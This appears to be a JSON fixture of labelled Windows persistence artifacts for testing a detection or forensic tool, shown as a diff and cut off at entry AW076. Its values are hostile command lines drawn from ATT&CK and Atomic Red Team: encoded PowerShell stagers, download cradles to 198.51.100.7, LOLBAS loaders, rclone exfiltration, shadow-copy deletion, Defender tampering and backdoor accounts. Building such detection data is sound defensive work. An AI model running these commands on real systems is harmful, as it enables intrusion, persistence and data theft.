@@ -1,0 +1,1792 @@
+[
+ {
+  "id": "AW001",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater",
+  "user": "User",
+  "source": "T1547.001 + T1059.001, Empire/Atomic style encoded stager"
+ },
+ {
+  "id": "AW002",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\svchost.exe",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Windows Host",
+  "user": "User",
+  "source": "T1547.001 + T1036.005 masquerade (commodity RATs)"
+ },
+ {
+  "id": "AW003",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "regsvr32.exe -s \"C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Ykqoaz\\ukwlq.dll\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\ukwlq",
+  "user": "User",
+  "source": "Qakbot Run key shape (public reporting)"
+ },
+ {
+  "id": "AW004",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "mshta.exe javascript:a=new ActiveXObject(\"WScript.Shell\");a.Run(\"powershell -nop -w hidden -c IEX([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((gp HKCU:\\Software\\xyz).d)))\",0);close()",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\xyz",
+  "user": "User",
+  "source": "Kovter/Poweliks fileless Run key shape"
+ },
+ {
+  "id": "AW005",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Windows\\System32\\wscript.exe //B //E:jscript C:\\ProgramData\\winupd.dat",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Run\\WinUpd",
+  "user": "System",
+  "source": "T1547.001 + T1036.008, script engine on a disguised extension"
+ },
+ {
+  "id": "AW006",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "\"C:\\Users\\alice\\AppData\\Local\\Temp\\update.exe\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Update",
+  "user": "User",
+  "source": "Atomic T1547.001 (payload in %TEMP%)"
+ },
+ {
+  "id": "AW007",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "cmd.exe /c start /min powershell -w 1 -ep bypass -f C:\\Users\\Public\\a.ps1",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\a",
+  "user": "User",
+  "source": "T1547.001, -w 1 numeric window style"
+ },
+ {
+  "id": "AW008",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "%COMSPEC% /c p^o^w^e^r^s^h^e^l^l -e JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBtAA==",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\s",
+  "user": "User",
+  "source": "caret obfuscation (Invoke-DOSfuscation shape)"
+ },
+ {
+  "id": "AW009",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Windows\\System32\\rundll32.exe shell32.dll,ShellExec_RunDLL C:\\ProgramData\\mscache\\u.exe",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Run\\mscache",
+  "user": "System",
+  "source": "LOLBAS shell32 ShellExec_RunDLL"
+ },
+ {
+  "id": "AW010",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\ProgramData\\Oracle\\java.exe -jar C:\\ProgramData\\Oracle\\upd.jar",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Run\\Java Update",
+  "user": "System",
+  "source": "STRRAT/Adwind jar persistence shape"
+ },
+ {
+  "id": "AW011",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Windows\\SysWOW64\\WinUpdate.exe",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Run\\WinUpdate",
+  "user": "System",
+  "source": "T1547.001, admin-level implant dropped in a system folder"
+ },
+ {
+  "id": "AW012",
+  "os": "windows",
+  "technique": "Registry RunOnce Key",
+  "artifact": "windows:persistence:registry_runonce_key",
+  "value": "rundll32.exe C:\\Windows\\Temp\\x64.dll,StartW",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\RunOnce\\x",
+  "user": "System",
+  "source": "Cobalt Strike DLL (StartW export) via RunOnce"
+ },
+ {
+  "id": "AW013",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "forfiles /p c:\\windows\\system32 /m notepad.exe /c \"C:\\Users\\Public\\Music\\run.exe\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\ff",
+  "user": "User",
+  "source": "LOLBAS forfiles indirect execution"
+ },
+ {
+  "id": "AW014",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "conhost.exe --headless cmd /c C:\\Users\\alice\\AppData\\Roaming\\upd.cmd",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\upd",
+  "user": "User",
+  "source": "conhost --headless proxy execution (2023-24 reporting)"
+ },
+ {
+  "id": "AW015",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:/Users/Public/svchost.exe",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\svc",
+  "user": "User",
+  "source": "forward-slash path variant of T1036.005"
+ },
+ {
+  "id": "AW016",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "pcalua.exe -a C:\\Users\\Public\\Documents\\payload.exe",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\pca",
+  "user": "User",
+  "source": "LOLBAS pcalua"
+ },
+ {
+  "id": "AW017",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "cmd /c \"bitsadmin /transfer j /download /priority high http://198.51.100.7/a.exe %TEMP%\\a.exe & %TEMP%\\a.exe\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\j",
+  "user": "User",
+  "source": "Atomic T1197 / T1105 bitsadmin"
+ },
+ {
+  "id": "AW018",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\ps",
+  "user": "User",
+  "source": "T1059.001 download cradle"
+ },
+ {
+  "id": "AW019",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "powershell.exe /w 1 /nop /e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\psl",
+  "user": "User",
+  "source": "PowerShell slash-prefixed parameters (/w /nop /e)"
+ },
+ {
+  "id": "AW020",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "powershell -eNcOdEdCoMmAnD SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\pse",
+  "user": "User",
+  "source": "mixed-case -EncodedCommand"
+ },
+ {
+  "id": "AW021",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Users\\alice\\AppData\\Local\\WinSvc\\Update.exe",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WinSvc",
+  "user": "User",
+  "source": "payload named like a Squirrel updater (name masquerade)"
+ },
+ {
+  "id": "AW022",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "odbcconf.exe /S /A {REGSVR \"C:\\Users\\Public\\o.dll\"}",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\odbc",
+  "user": "User",
+  "source": "LOLBAS odbcconf REGSVR (T1218.008)"
+ },
+ {
+  "id": "AW023",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "cmstp.exe /ni /s C:\\Users\\Public\\c.inf",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\cm",
+  "user": "User",
+  "source": "LOLBAS cmstp (T1218.003)"
+ },
+ {
+  "id": "AW024",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "wscript.exe /e:vbscript C:\\Users\\alice\\Pictures\\thumbs.db",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\thumbs",
+  "user": "User",
+  "source": "script in a .db file (T1036.008)"
+ },
+ {
+  "id": "AW025",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\ｓvchost.exe",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\host",
+  "user": "User",
+  "source": "unicode look-alike of svchost.exe (fullwidth s)"
+ },
+ {
+  "id": "AW026",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Windows\\System32\\cmd.exe /c \"set x=pow&&set y=ershell&&call %x%%y% -w hidden -c iex(iwr http://198.51.100.7/a)\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\v",
+  "user": "User",
+  "source": "cmd variable concatenation (DOSfuscation)"
+ },
+ {
+  "id": "AW027",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U C:\\Users\\Public\\a.dll",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\iu",
+  "user": "User",
+  "source": "Atomic T1218.004 InstallUtil"
+ },
+ {
+  "id": "AW028",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe C:\\ProgramData\\build.xml",
+  "path": "SOFTWARE:Microsoft\\Windows\\CurrentVersion\\Run\\msb",
+  "user": "System",
+  "source": "Atomic T1127.001 MSBuild inline task"
+ },
+ {
+  "id": "AW029",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "rundll32.exe C:\\Users\\alice\\AppData\\Roaming\\wermgr.dll,DllRegisterServer",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\wer",
+  "user": "User",
+  "source": "commodity loader DLL via rundll32 (IcedID/Bumblebee shape)"
+ },
+ {
+  "id": "AW030",
+  "os": "windows",
+  "technique": "Registry Run Key",
+  "artifact": "windows:persistence:registry_run_key",
+  "value": "\"C:\\Program Files\\Internet Explorer\\iexplore.exe\" -extoff \"C:\\Users\\Public\\x.hta\"",
+  "path": "NTUSER.DAT:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\ie",
+  "user": "User",
+  "source": "generic: trusted host binary with attacker file as argument"
+ },
+ {
+  "id": "AW031",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "cmd.exe /c powershell.exe -nop -w hidden -c \"IEX ((new-object net.webclient).downloadstring('http://198.51.100.7/a'))\"",
+  "path": "SYSTEM:ControlSet001\\Services\\abcdefg",
+  "user": "System",
+  "source": "Cobalt Strike / Atomic T1543.003 service command"
+ },
+ {
+  "id": "AW032",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "%COMSPEC% /b /c start /b /min powershell.exe -nop -w hidden -encodedcommand JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBtAA==",
+  "path": "SYSTEM:ControlSet001\\Services\\a1b2c3",
+  "user": "System",
+  "source": "Metasploit/Cobalt Strike psexec_psh service"
+ },
+ {
+  "id": "AW033",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "C:\\Windows\\PSEXESVC.exe",
+  "path": "SYSTEM:ControlSet001\\Services\\PSEXESVC",
+  "user": "System",
+  "source": "T1569.002 PsExec service left behind"
+ },
+ {
+  "id": "AW034",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "C:\\Windows\\Temp\\svc_update.exe",
+  "path": "SYSTEM:ControlSet001\\Services\\SvcUpdate",
+  "user": "System",
+  "source": "T1543.003 service binary in Windows\\Temp"
+ },
+ {
+  "id": "AW035",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "\"C:\\ProgramData\\AnyDesk\\AnyDesk.exe\" --service",
+  "path": "SYSTEM:ControlSet001\\Services\\AnyDesk",
+  "user": "System",
+  "source": "ransomware-affiliate AnyDesk install into ProgramData (CISA advisories)"
+ },
+ {
+  "id": "AW036",
+  "os": "windows",
+  "technique": "ServiceDll Hijacking",
+  "artifact": "windows:persistence:servicedll_hijacking",
+  "value": "C:\\ProgramData\\Microsoft\\Network\\svc.dll",
+  "path": "SYSTEM:ControlSet001\\Services\\IKEEXT\\Parameters\\ServiceDll",
+  "user": "System",
+  "source": "T1543.003 ServiceDll replaced"
+ },
+ {
+  "id": "AW037",
+  "os": "windows",
+  "technique": "ServiceDll Hijacking",
+  "artifact": "windows:persistence:servicedll_hijacking",
+  "value": "C:\\Windows\\System32\\ikeext2.dll",
+  "path": "SYSTEM:ControlSet001\\Services\\NetSvcX\\Parameters\\ServiceDll",
+  "user": "System",
+  "source": "svchost ServiceDll implant inside System32 (PlugX/Winnti shape)"
+ },
+ {
+  "id": "AW038",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "C:\\Windows\\system32\\cmd.exe /c echo abcdef > \\\\.\\pipe\\abcdef",
+  "path": "SYSTEM:ControlSet001\\Services\\abcdef",
+  "user": "System",
+  "source": "Meterpreter getsystem named-pipe service (T1134)"
+ },
+ {
+  "id": "AW039",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "\\\\10.0.0.5\\ADMIN$\\a1b2c3d.exe",
+  "path": "SYSTEM:ControlSet001\\Services\\a1b2c3d",
+  "user": "System",
+  "source": "Cobalt Strike / Impacket psexec service binary on ADMIN$"
+ },
+ {
+  "id": "AW040",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "\\??\\C:\\Windows\\System32\\drivers\\RTCore64.sys",
+  "path": "SYSTEM:ControlSet001\\Services\\RTCore64",
+  "user": "System",
+  "source": "BYOVD driver service (T1068 / T1543.003)"
+ },
+ {
+  "id": "AW041",
+  "os": "windows",
+  "technique": "Service Failure Command",
+  "artifact": "windows:persistence:service_failure_command",
+  "value": "C:\\Windows\\System32\\cmd.exe /c net user backdoor P@ssw0rd1 /add",
+  "path": "SYSTEM:ControlSet001\\Services\\Fax\\FailureCommand",
+  "user": "System",
+  "source": "T1543.003 service failure command"
+ },
+ {
+  "id": "AW042",
+  "os": "windows",
+  "technique": "Windows Service",
+  "artifact": "windows:persistence:windows_service",
+  "value": "C:\\Windows\\System32\\svchosts.exe -k netsvcs",
+  "path": "SYSTEM:ControlSet001\\Services\\WinDefSvc",
+  "user": "System",
+  "source": "typosquatted system name inside System32 (admin-level)"
+ },
+ {
+  "id": "AW043",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "cmd.exe /c vssadmin delete shadows /all /quiet",
+  "path": "Windows\\System32\\Tasks\\Cleanup",
+  "user": "System",
+  "source": "ransomware pre-encryption task (T1490)"
+ },
+ {
+  "id": "AW044",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "powershell.exe -ExecutionPolicy Bypass -File C:\\Users\\Public\\Documents\\upd.ps1",
+  "path": "Windows\\System32\\Tasks\\Updater",
+  "user": "System",
+  "source": "Atomic T1053.005"
+ },
+ {
+  "id": "AW045",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Users\\alice\\AppData\\Local\\wlanapi\\certmgr.exe",
+  "path": "Windows\\System32\\Tasks\\certmgr",
+  "user": "System",
+  "source": "Emotet-style random AppData\\Local subfolder"
+ },
+ {
+  "id": "AW046",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "rundll32.exe \"C:\\Users\\alice\\AppData\\Roaming\\{1A2B3C4D-0000-1111-2222-333344445555}\\license.dat\",init",
+  "path": "Windows\\System32\\Tasks\\{1A2B3C4D}",
+  "user": "System",
+  "source": "IcedID license.dat task (public reporting)"
+ },
+ {
+  "id": "AW047",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "mshta.exe http://198.51.100.7/update.hta",
+  "path": "Windows\\System32\\Tasks\\MsUpdate",
+  "user": "System",
+  "source": "Atomic T1218.005"
+ },
+ {
+  "id": "AW048",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "regsvr32.exe /s /n /u /i:http://198.51.100.7/a.sct scrobj.dll",
+  "path": "Windows\\System32\\Tasks\\Sq",
+  "user": "System",
+  "source": "Squiblydoo, Atomic T1218.010"
+ },
+ {
+  "id": "AW049",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\msiexec.exe /q /i http://198.51.100.7/a.msi",
+  "path": "Windows\\System32\\Tasks\\Msi",
+  "user": "System",
+  "source": "Atomic T1218.007"
+ },
+ {
+  "id": "AW050",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\Tasks\\conhost.exe",
+  "path": "Windows\\System32\\Tasks\\conhost",
+  "user": "System",
+  "source": "T1036.005 system name in Windows\\Tasks"
+ },
+ {
+  "id": "AW051",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "wscript.exe \"C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Templates\\adobe.js\"",
+  "path": "Windows\\System32\\Tasks\\Adobe Sync",
+  "user": "System",
+  "source": "Gootloader/SocGholish JS task shape"
+ },
+ {
+  "id": "AW052",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\curl.exe -o C:\\Users\\Public\\a.exe http://198.51.100.7/a.exe",
+  "path": "Windows\\System32\\Tasks\\dl",
+  "user": "System",
+  "source": "T1105 curl.exe"
+ },
+ {
+  "id": "AW053",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\certutil.exe -urlcache -f http://198.51.100.7/a.txt C:\\ProgramData\\a.txt",
+  "path": "Windows\\System32\\Tasks\\cu",
+  "user": "System",
+  "source": "LOLBAS certutil, Atomic T1105"
+ },
+ {
+  "id": "AW054",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "cmd /c \"echo open 198.51.100.7>C:\\ProgramData\\f.txt&echo get a.exe>>C:\\ProgramData\\f.txt&ftp -s:C:\\ProgramData\\f.txt\"",
+  "path": "Windows\\System32\\Tasks\\ftp",
+  "user": "System",
+  "source": "LOLBAS ftp -s script"
+ },
+ {
+  "id": "AW055",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Users\\Public\\Libraries\\rclone.exe copy \\\\FS01\\share remote:exfil --config C:\\Users\\Public\\Libraries\\rc.conf",
+  "path": "Windows\\System32\\Tasks\\Sync",
+  "user": "System",
+  "source": "rclone exfiltration task (ransomware affiliates)"
+ },
+ {
+  "id": "AW056",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\ProgramData\\ngrok.exe tcp 3389",
+  "path": "Windows\\System32\\Tasks\\ng",
+  "user": "System",
+  "source": "ngrok RDP tunnel (CISA advisories)"
+ },
+ {
+  "id": "AW057",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\wbem\\WMIC.exe process call create \"C:\\ProgramData\\a.exe\"",
+  "path": "Windows\\System32\\Tasks\\wm",
+  "user": "System",
+  "source": "T1047 WMIC process create from a task"
+ },
+ {
+  "id": "AW058",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "powershell.exe -WindowStyle Hidden -Command \"Add-MpPreference -ExclusionPath C:\\Users\\Public\"",
+  "path": "Windows\\System32\\Tasks\\Excl",
+  "user": "System",
+  "source": "T1562.001 Defender exclusion"
+ },
+ {
+  "id": "AW059",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -c \"$c=(Get-ItemProperty HKCU:\\Software\\Classes\\abc).d;IEX ([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($c)))\"",
+  "path": "Windows\\System32\\Tasks\\abc",
+  "user": "System",
+  "source": "fileless: payload stored in registry"
+ },
+ {
+  "id": "AW060",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\spool\\drivers\\color\\svchost.exe",
+  "path": "Windows\\System32\\Tasks\\Color",
+  "user": "System",
+  "source": "T1036.005 in spool\\drivers\\color"
+ },
+ {
+  "id": "AW061",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\schtasks.exe /Change /TN \"\\Microsoft\\Windows\\Defender\\Windows Defender Scheduled Scan\" /Disable",
+  "path": "Windows\\System32\\Tasks\\tw",
+  "user": "System",
+  "source": "T1562.001 disabling Defender tasks"
+ },
+ {
+  "id": "AW062",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "C:\\Windows\\System32\\net1.exe user support Summer2026! /add",
+  "path": "Windows\\System32\\Tasks\\adduser",
+  "user": "System",
+  "source": "T1136.001 via net1.exe"
+ },
+ {
+  "id": "AW063",
+  "os": "windows",
+  "technique": "Scheduled Task (XML)",
+  "artifact": "windows:persistence:scheduled_task__xml_",
+  "value": "\"C:\\Program Files\\7-Zip\\7z.exe\" a -pS3cret -mhe C:\\Windows\\Temp\\d.7z \\\\FS01\\finance",
+  "path": "Windows\\System32\\Tasks\\arc",
+  "user": "System",
+  "source": "T1560.001 archive for exfiltration"
+ },
+ {
+  "id": "AW064",
+  "os": "windows",
+  "technique": "WMI Event Subscription",
+  "artifact": "windows:persistence:wmi_event_subscription",
+  "value": "powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+  "path": "WMI subscription: consumer CommandLineEventConsumer=\"Updater\" bound to filter \"Updater\"",
+  "user": "System",
+  "source": "Atomic T1546.003 / PowerSploit"
+ },
+ {
+  "id": "AW065",
+  "os": "windows",
+  "technique": "WMI Event Subscription",
+  "artifact": "windows:persistence:wmi_event_subscription",
+  "value": "C:\\Windows\\System32\\wbem\\scrcons_helper.exe",
+  "path": "WMI subscription: consumer CommandLineEventConsumer=\"SCM Events\" bound to filter \"SCM Events\"",
+  "user": "System",
+  "source": "T1546.003 with a binary dropped in wbem"
+ },
+ {
+  "id": "AW066",
+  "os": "windows",
+  "technique": "WMI Event Subscription",
+  "artifact": "windows:persistence:wmi_event_subscription",
+  "value": "Set objShell = CreateObject(\"WScript.Shell\") : objShell.Run \"C:\\ProgramData\\upd.exe\", 0, False",
+  "path": "WMI subscription: consumer ActiveScriptEventConsumer=\"Upd\" bound to filter \"Upd\", script in VBScript",
+  "user": "System",
+  "source": "T1546.003 ActiveScriptEventConsumer"
+ },
+ {
+  "id": "AW067",
+  "os": "windows",
+  "technique": "Image file execution options",
+  "artifact": "windows:persistence:image_file_execution_options",
+  "value": "C:\\Windows\\System32\\cmd.exe",
+  "path": "SOFTWARE:Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe\\Debugger",
+  "user": "System/User",
+  "source": "Atomic T1546.008 sticky keys"
+ },
+ {
+  "id": "AW068",
+  "os": "windows",
+  "technique": "Silent Process Exit Monitor",
+  "artifact": "windows:persistence:silent_process_exit_monitor",
+  "value": "C:\\Users\\Public\\m.exe",
+  "path": "SOFTWARE:Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe",
+  "user": "System",
+  "source": "Atomic T1546.012 SilentProcessExit"
+ },
+ {
+  "id": "AW069",
+  "os": "windows",
+  "technique": "AppInit DLLs",
+  "artifact": "windows:persistence:appinit_dlls",
+  "value": "C:\\ProgramData\\hook64.dll",
+  "path": "SOFTWARE:Microsoft\\Windows NT\\CurrentVersion\\Windows",
+  "user": "System",
+  "source": "Atomic T1546.010"
+ },
+ {
+  "id": "AW070",
+  "os": "windows",
+  "technique": "AppCertDlls properties.",
+  "artifact": "windows:persistence:appcertdlls_properties_",
+  "value": "C:\\Windows\\System32\\evilcert.dll",
+  "path": "SYSTEM:ControlSet001\\Control\\Session Manager\\AppCertDlls",
+  "user": "System",
+  "source": "Atomic T1546.009"
+ },
+ {
+  "id": "AW071",
+  "os": "windows",
+  "technique": "Winlogon Userinit Property",
+  "artifact": "windows:persistence:winlogon_userinit_property",
+  "value": "C:\\Windows\\system32\\userinit.exe,C:\\Users\\Public\\up.exe",
+  "path": "SOFTWARE:Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Userinit",
+  "user": "System",
+  "source": "Atomic T1547.004"
+ },
+ {
+  "id": "AW072",
+  "os": "windows",
+  "technique": "Winlogon shell Property",
+  "artifact": "windows:persistence:winlogon_shell_property",
+  "value": "explorer.exe, C:\\ProgramData\\shell.exe",
+  "path": "SOFTWARE:Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Shell",
+  "user": "System",
+  "source": "Atomic T1547.004"
+ },
+ {
+  "id": "AW073",
+  "os": "windows",
+  "technique": "LSA Security Packages",
+  "artifact": "windows:persistence:lsa_security_packages",
+  "value": "mimilib",
+  "path": "SYSTEM\\ControlSet001\\Control\\Lsa",
+  "user": "System",
+  "source": "mimikatz mimilib SSP, Atomic T1547.005"
+ },
+ {
+  "id": "AW074",
+  "os": "windows",
+  "technique": "LSA Notification Packages",
+  "artifact": "windows:persistence:lsa_notification_packages",
+  "value": "evilpwfilter",
+  "path": "SYSTEM\\ControlSet001\\Control\\Lsa",
+  "user": "System",
+  "source": "password filter DLL, T1556.002"
+ },
+ {
+  "id": "AW075",
+  "os": "windows",
+  "technique": "Security Support Provider",
+  "artifact": "windows:persistence:security_support_provider",
+  "value": "mimilib.dll",
+  "path": "SYSTEM:ControlSet001\\Control\\SecurityProviders\\SecurityProviders",
+  "user": "System",
+  "source": "T1547.005"
+ },
+ {
+  "id": "AW076",
+  "os": "windows",
